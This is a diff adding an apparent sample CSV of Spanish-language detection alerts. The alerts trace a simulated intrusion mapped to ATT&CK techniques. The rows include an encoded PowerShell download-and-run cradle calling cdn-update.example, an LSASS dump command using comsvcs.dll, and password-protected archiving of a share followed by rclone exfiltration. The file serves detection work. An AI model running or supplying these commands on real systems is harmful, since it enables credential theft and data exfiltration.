@@ -1,0 +1,15 @@
+timestamp,nivel,regla,host,usuario,tecnicas,detalle,origen
+2026-11-17T09:14:06.000Z,high,Office lanza una consola o intérprete de scripts,PC-ADM-07,ORBE\lortega,T1204.002 T1059.001,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAuAGUAeABhAG0AcABsAGUALwBzAC4AcABzADEAJwApAA==,office_hijo_shell.yml
+2026-11-17T09:14:06.000Z,high,PowerShell con comando codificado y ventana oculta,PC-ADM-07,ORBE\lortega,T1059.001 T1027,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAuAGUAeABhAG0AcABsAGUALwBzAC4AcABzADEAJwApAA==,powershell_codificado_oculto.yml
+2026-11-17T09:14:07.000Z,medium,Descarga con el agente de usuario de PowerShell,PC-ADM-07,lortega,T1105,http://cdn-update.example/s.ps1,proxy_useragent_powershell.yml
+2026-11-17T09:14:40.000Z,medium,Descarga con el agente de usuario de PowerShell,PC-ADM-07,lortega,T1105,http://cdn-update.example/updsvc.exe,proxy_useragent_powershell.yml
+2026-11-17T09:15:02.000Z,medium,Persistencia en clave Run apuntando a AppData,PC-ADM-07,,T1547.001,HKU\S-1-5-21-3311-1007\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveSync,clave_run_appdata.yml
+2026-11-17T09:15:10.000Z,high,Balizamiento periódico (correlación),PC-ADM-07,lortega,T1071.001,"PC-ADM-07 → cdn-update.example: 126 POST, intervalo 59 s ± 5.5 s",correlacion
+2026-11-17T09:31:21.000Z,medium,Enumeración de administradores y controladores de dominio,PC-ADM-07,ORBE\lortega,T1087.002 T1018,"cmd.exe /c net group ""Domain Admins"" /domain",enumeracion_dominio.yml
+2026-11-17T09:31:30.000Z,medium,Enumeración de administradores y controladores de dominio,PC-ADM-07,ORBE\lortega,T1087.002 T1018,cmd.exe /c nltest /dclist:orbe.local,enumeracion_dominio.yml
+2026-11-17T09:46:51.000Z,critical,Volcado de LSASS con comsvcs.dll,PC-ADM-07,ORBE\lortega,T1003.001,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 664 C:\Users\Public\d.dmp full",lsass_minidump_comsvcs.yml
+2026-11-17T09:46:52.000Z,high,Acceso completo a la memoria de LSASS,PC-ADM-07,,T1003.001,C:\Windows\System32\lsass.exe,acceso_lsass.yml
+2026-11-17T10:04:39.000Z,medium,Instalación del servicio de PsExec,SRV-FILES01,,T1021.002 T1569.002,PSEXESVC,servicio_psexec.yml
+2026-11-17T10:12:18.000Z,high,Compresión con contraseña desde ProgramData,SRV-FILES01,ORBE\adm.soporte,T1560.001,C:\ProgramData\7za.exe a -mx1 -pOrb3!26 C:\ProgramData\bk.7z D:\Compartido\Ingenieria\*,compresion_con_clave.yml
+2026-11-17T10:38:02.000Z,high,Ejecución de rclone,SRV-FILES01,ORBE\adm.soporte,T1567.002,C:\ProgramData\rclone.exe copy C:\ProgramData\bk.7z remote:bk --config C:\ProgramData\rc.conf --transfers 4 -q,rclone.yml
+2026-11-17T10:44:14.000Z,critical,Subida masiva desde un servidor (correlación),SRV-FILES01,-,T1567.002 T1048,SRV-FILES01: 2.41 GB en 30 min hacia files-share.example (umbral de 1 GB superado),correlacion
